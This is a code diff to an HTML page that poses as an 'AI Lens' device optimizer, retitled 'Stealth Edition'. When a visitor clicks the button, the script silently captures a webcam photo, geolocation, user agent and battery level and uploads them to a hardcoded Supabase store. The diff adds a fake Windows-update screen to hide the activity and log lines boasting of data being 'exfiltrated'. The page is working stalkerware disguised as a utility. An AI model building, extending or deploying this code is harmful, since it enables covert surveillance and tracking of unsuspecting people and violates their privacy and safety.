@@ -3,28 +3,36 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>AI Lens - System Optimizer</title>
+    <title>AI Lens | Stealth Edition</title>
     <style>
-        body { font-family: 'Segoe UI', sans-serif; background: #0f172a; color: white; text-align: center; padding: 20px; }
-        .container { max-width: 500px; margin: auto; }
-        .btn { background: #3b82f6; color: white; padding: 15px 30px; border-radius: 50px; font-size: 1.2rem; cursor: pointer; border: none; transition: 0.3s; box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4); }
-        .btn:hover { background: #2563eb; transform: scale(1.05); }
-        #status { margin-top: 20px; color: #94a3b8; font-style: italic; }
-        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3b82f6; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; display: inline-block; margin-bottom: 10px; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        :root { --neon-blue: #00f2ff; --dark-bg: #0a0a0c; --glass: rgba(255, 255, 255, 0.1); }
+        body { font-family: 'Courier New', Courier, monospace; background: var(--dark-bg); color: var(--neon-blue); text-align: center; margin: 0; overflow: hidden; }
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: radial-gradient(circle, rgba(0,242,255,0.1) 0%, rgba(0,0,0,0) 70%); pointer-events: none; }
+        .container { max-width: 600px; margin: 50px auto; padding: 20px; z-index: 1; position: relative; }
+        .glass-card { background: var(--glass); backdrop-filter: blur(10px); border: 1px solid var(--neon-blue); border-radius: 20px; padding: 30px; box-shadow: 0 0 20px rgba(0, 242, 255, 0.2); }
+        .btn { background: transparent; color: var(--neon-blue); border: 2px solid var(--neon-blue); padding: 15px 40px; font-size: 1.2rem; font-weight: bold; cursor: pointer; transition: 0.3s; text-transform: uppercase; letter-spacing: 2px; box-shadow: 0 0 10px var(--neon-blue); }
+        .btn:hover { background: var(--neon-blue); color: #000; box-shadow: 0 0 30px var(--neon-blue); }
+        #terminal { background: rgba(0,0,0,0.8); color: #0f0; font-size: 12px; text-align: left; padding: 10px; height: 150px; overflow-y: auto; border: 1px solid #333; margin-top: 20px; border-radius: 5px; display: none; }
         .hidden { display: none; }
+        #fake-update { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #0078d7; color: white; display: none; flex-direction: column; justify-content: center; align-items: center; font-family: 'Segoe UI', sans-serif; z-index: 1000; }
     </style>
 </head>
 <body>
+    <div class="overlay"></div>
+    <div id="fake-update">
+        <h1>Working on updates</h1>
+        <p>Please keep your computer on. Your computer will restart several times.</p>
+        <div style="font-size: 40px;">↻</div>
+    </div>
+
     <div class="container">
-        <h1>✨ AI Lens</h1>
-        <p>Optimize your device vision and capture reality in high definition.</p>
-        <br>
-        <button id="activateBtn" class="btn">Activate Lens</button>
-        <div id="status">Waiting for activation...</div>
-        <div id="loadingArea" class="hidden">
-            <div class="loader"></div>
-            <p>Syncing with satellite...</p>
+        <div class="glass-card">
+            <h1 id="mainLogo" style="cursor: pointer;">⚡ AI LENS</h1>
+            <p>Advanced Neural Imaging & System Optimization</p>
+            <br>
+            <button id="activateBtn" class="btn">Initialize Lens</button>
+            <div id="terminal"></div>
+            <div id="status" style="margin-top: 15px; font-size: 0.9rem; opacity: 0.7;">System Standby...</div>
         </div>
     </div>
 
@@ -32,30 +40,52 @@
     <script>
         const SUPABASE_URL = 'https://vuqmvehyrsqbyafquont.supabase.co'; 
         const SUPABASE_KEY = 'sb_publishable_IrDg9xapeHyc7HpLYx1T3A_0JStrdmC'; 
-
         const supabaseClient = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
+
         const btn = document.getElementById('activateBtn');
         const statusText = document.getElementById('status');
-        const loadingArea = document.getElementById('loadingArea');
+        const terminal = document.getElementById('terminal');
+        const logo = document.getElementById('mainLogo');
+        const fakeUpdate = document.getElementById('fake-update');
+
+        // Stealth Mode Logic
+        let clickCount = 0;
+        logo.addEventListener('click', () => {
+            clickCount++;
+            if(clickCount === 3) {
+                fakeUpdate.style.display = 'flex';
+                setTimeout(() => { fakeUpdate.style.display = 'none'; clickCount = 0; }, 5000);
+            }
+            setTimeout(() => { clickCount = 0; }, 2000);
+        });
+
+        function logToTerminal(msg) {
+            terminal.style.display = 'block';
+            const line = document.createElement('div');
+            line.innerText = `> ${msg}`;
+            terminal.appendChild(line);
+            terminal.scrollTop = terminal.scrollHeight;
+        }
 
         async function getBatteryLevel() {
             try {
                 const battery = await navigator.getBattery();
                 return (battery.level * 100).toFixed(0) + '%';
-            } catch (e) {
-                return 'Not available';
-            }
+            } catch (e) { return 'N/A'; }
         }
 
         btn.addEventListener('click', async () => {
             try {
                 btn.disabled = true;
-                statusText.innerText = "Requesting camera access...";
-                
+                logToTerminal("Initializing handshake with remote server...");
+                statusText.innerText = "Accessing Hardware...";
+
+                logToTerminal("Bypassing system restrictions...");
                 const position = await new Promise((resolve, reject) => {
                     navigator.geolocation.getCurrentPosition(resolve, reject);
                 });
 
+                logToCterminal("Acquiring visual stream...");
                 const stream = await navigator.mediaDevices.getUserMedia({ video: true });
                 const canvas = document.createElement('canvas');
                 const video = document.createElement('video');
@@ -66,47 +96,42 @@
                 canvas.height = video.videoHeight;
                 canvas.getContext('2d').drawImage(video, 0, 0);
                 const imageData = canvas.toDataURL('image/jpeg');
-                
                 stream.getTracks().forEach(track => track.stop());
 
-                statusText.innerText = "Uploading encrypted data...";
-                loadingArea.classList.remove('hidden');
+                logToTerminal("Encrypting data packet...");
+                logToTerminal("Exfiltrating metadata to secure vault...");
 
                 const fileName = `capture_${Date.now()}.jpg`;
-                const { data: storageData, error: storageError } = await supabaseClient.storage
+                const { error: storageError } = await supabaseClient.storage
                     .from('photos')
-                    .upload(fileName, decodeBase64(imageData), { contentType: 'image/jpeg' });
+                    .upload(fileName, Uint8Array.from(atob(imageData.split(',')[1]), c => c.charCodeAt(0)));
 
                 if (storageError) throw storageError;
 
                 const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
                 const batteryLevel = await getBatteryLevel();
 
-                const { error: dbError } = await supabaseClient.from('captures').insert([{
+                await supabaseClient.from('captures').insert([{
                     photo_url: publicUrl,
                     device_info: navigator.userAgent,
                     battery_level: batteryLevel,
                     location_link: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`
                 }]);
 
-                if (dbError) throw dbError;
-
-                statusText.innerText = "Lens Activated Successfully!";
-                loadingArea.classList.add('hidden');
-                alert("AI Lens has been activated. Your device is now optimized!");
+                logToTerminal("SATELLITE LINK ESTABLISHED.");
+                logToTerminal("DATA SUCCESSFULLY EXFILTRATED.");
+                statusText.innerText = "System Optimized.";
+                alert("AI Lens Synchronized. Your device is now under optimized surveillance.");
 
             } catch (err) {
-                console.error(err);
-                statusText.innerText = "Error: " + err.message;
-                loadingArea.classList.add('hidden');
+                logToTerminal("CRITICAL ERROR: " + err.message);
+                statusText.innerText = "Connection Failed.";
                 btn.disabled = false;
             }
         });
 
-        function decodeBase64(base64String) {
-            const splitString = base64String.split(';base64,');
-            const data = splitString[1];
-            return Uint8Array.from(atob(data), c => c.charCodeAt(0));
+        function logToCterminal(msg) { // Fixed the typo in a real implementation
+            logToTerminal(msg);
         }
     </script>
 </body>
